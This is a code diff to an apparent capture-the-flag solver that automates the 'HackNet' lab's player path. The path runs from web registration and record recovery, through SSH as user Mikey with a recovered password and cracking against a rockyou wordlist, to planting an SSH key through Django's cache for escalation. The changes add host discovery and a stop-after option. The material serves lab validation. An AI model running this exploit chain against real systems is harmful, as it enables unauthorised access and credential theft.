@@ -113,7 +113,7 @@ def register_and_login(
             "username": username,
             "password": password,
         },
-        headers={"Referer": f"{base_url}/register"},
+        headers={"Referer": f"http://{session.headers['Host']}/register"},
         timeout=timeout,
     )
     if response.status_code != 200 or "User created" not in response.text:
@@ -129,7 +129,7 @@ def register_and_login(
             "email": email,
             "password": password,
         },
-        headers={"Referer": f"{base_url}/login"},
+        headers={"Referer": f"http://{session.headers['Host']}/login"},
         allow_redirects=False,
         timeout=timeout,
     )
@@ -158,7 +158,7 @@ def recover_web_record(
             "is_public": "on",
         },
         files={"picture": ("", b"", "application/octet-stream")},
-        headers={"Referer": f"{base_url}/profile/edit"},
+        headers={"Referer": f"http://{session.headers['Host']}/profile/edit"},
         allow_redirects=False,
         timeout=timeout,
     )
@@ -173,7 +173,7 @@ def recover_web_record(
         f"{base_url}/like/23",
         data={"csrfmiddlewaretoken": csrf(session)},
         headers={
-            "Referer": f"{base_url}/explore",
+            "Referer": f"http://{session.headers['Host']}/explore",
             "X-Requested-With": "XMLHttpRequest",
         },
         timeout=timeout,
@@ -446,12 +446,12 @@ def main() -> int:
         description="Verify the real HackNet player path over HTTP, SSH and SFTP."
     )
     parser.add_argument("--base-url", required=True, help="Target HTTP URL, e.g. http://10.0.0.8")
-    parser.add_argument("--http-host", default="hacknet.trytopwn.test")
     parser.add_argument("--ssh-host", help="SSH host; defaults to the hostname in --base-url")
     parser.add_argument("--ssh-port", type=int, default=22)
     parser.add_argument("--wordlist", default="/usr/share/wordlists/rockyou.txt")
     parser.add_argument("--workdir", default=".hacknet-player-path")
     parser.add_argument("--timeout", type=int, default=15)
+    parser.add_argument("--stop-after", choices=("web", "user", "root"), default="root")
     args = parser.parse_args()
 
     base_url = args.base_url.rstrip("/")
@@ -460,9 +460,18 @@ def main() -> int:
         parser.error("--base-url must be an HTTP origin without a path")
 
     ssh_host = args.ssh_host or parsed.hostname
-    http_host = args.http_host
     workdir = Path(args.workdir).expanduser().resolve()
     workdir.mkdir(parents=True, exist_ok=True)
+
+    # Begin with the target address only. The default Nginx vhost redirects
+    # to the canonical community hostname; discover it from that real response.
+    initial = requests.get(base_url + "/", allow_redirects=False, timeout=args.timeout)
+    location = initial.headers.get("Location", "")
+    discovered = urlsplit(location)
+    if initial.status_code not in (301, 302, 307, 308) or discovered.scheme != "http" or not discovered.netloc:
+        raise RuntimeError("The target did not reveal its community hostname through the initial HTTP redirect")
+    http_host = discovered.netloc
+    print(f"  PASS: initial target response reveals the application host {http_host}")
 
     session = requests.Session()
     session.headers.update(
@@ -484,6 +493,9 @@ def main() -> int:
         email, _username = register_and_login(session, base_url, args.timeout)
         web_flag, mikey_password = recover_web_record(session, base_url, email, args.timeout)
         print("  PASS: Web checkpoint recovered from the Mikey member record")
+        if args.stop_after == "web":
+            print("\\nSUCCESS: the Web Challenge was completed through the real player path.")
+            return 0
 
         print("[2/7] Authenticating to OpenSSH as Mikey and reading the User Flag...")
         mikey = ssh_connect(
@@ -498,6 +510,9 @@ def main() -> int:
             "User",
         )
         print("  PASS: Mikey SSH and User Flag")
+        if args.stop_after == "user":
+            print("\\nSUCCESS: the cumulative Web and User Challenge was completed through the real player path.")
+            return 0
 
         print("[3/7] Replacing Django's real cache Header Registry as Mikey...")
         sandy, sandy_comment, cache_path, cache_backup = install_sandy_key_via_cache(
